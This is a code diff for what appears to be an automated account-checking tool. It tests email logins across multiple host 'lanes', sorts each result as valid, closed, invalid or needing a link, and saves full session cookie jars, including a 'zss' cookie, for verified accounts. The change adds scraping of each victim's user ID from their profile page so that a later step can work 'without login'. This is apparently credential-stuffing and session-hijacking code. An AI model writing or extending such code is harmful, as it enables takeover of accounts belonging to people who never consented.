@@ -692,9 +692,13 @@ const lanes = HOSTS.map((host, idx) => ({
 
       let profileStatus = null, zss = null, cookieJar = null;
       let cookieJarObj = null;
+      let userId = null;
       if (isSuccess) {
         await sleep(2000);
-        profileStatus = await ev(lane, `(async()=>{ try { const r=await fetch('/profile',{credentials:'include'}); return r.status; } catch(e){ return -1; } })()`);
+        // /profile is already fetched for the status check; pull the userid from its
+        // user_details link so enrich-fast can fill the profile URL/stats without login.
+        const profRaw = await ev(lane, `(async()=>{ try { const r=await fetch('/profile',{credentials:'include'}); const t=await r.text(); const m=String(t).match(/user_details\\?userid=([A-Za-z0-9_-]+)/); return JSON.stringify({s:r.status,uid:m?m[1]:null}); } catch(e){ return JSON.stringify({s:-1,uid:null}); } })()`);
+        try { const pj = JSON.parse(profRaw || '{}'); profileStatus = pj.s; userId = pj.uid || null; } catch (e) { profileStatus = -1; }
         const ck = await sendS(lane, 'Network.getAllCookies', {});
         const all = (ck && ck.result && ck.result.cookies) || [];
         zss = all.filter(x => x.name === 'zss').map(x => ({ d: x.domain, len: (x.value || '').length }));
@@ -709,11 +713,11 @@ const lanes = HOSTS.map((host, idx) => ({
         success--; unknown++; isSuccess = false;
       }
       if (verified) {
-        successes.push({ email: c.email, lane: lane.host, profileStatus, zss });
-        recSecret({ email: c.email, cookies: cookieJarObj });
+        successes.push({ email: c.email, lane: lane.host, profileStatus, zss, userId });
+        recSecret({ email: c.email, cookies: cookieJarObj, userId });
       }
       const verdict = verified ? 'valid' : isClosed ? 'closed' : isInvalid ? 'invalid' : isUnable ? 'unable' : isLink ? (linkKind === 'delivery' ? 'link_delivery' : 'link_device') : 'unknown';
-      rec({ i: i + 1, email: c.email, lane: lane.host, status: r.status, verdict, linkKind: isLink ? linkKind : 'none', success: verified, validated: isInvalid, unable: isUnable, link: isLink, closed: isClosed, tokLen: String(tok || '').length, tokMs, postMs, profileStatus, zss: zss ? zss.length : 0, zssLen, cookieSaved: verified && !!cookieJar, ms: tokMs + postMs });
+      rec({ i: i + 1, email: c.email, lane: lane.host, status: r.status, verdict, linkKind: isLink ? linkKind : 'none', success: verified, validated: isInvalid, unable: isUnable, link: isLink, closed: isClosed, tokLen: String(tok || '').length, tokMs, postMs, profileStatus, zss: zss ? zss.length : 0, zssLen, cookieSaved: verified && !!cookieJar, userId: userId || null, ms: tokMs + postMs });
       fin = true;
 
       if (verified) {
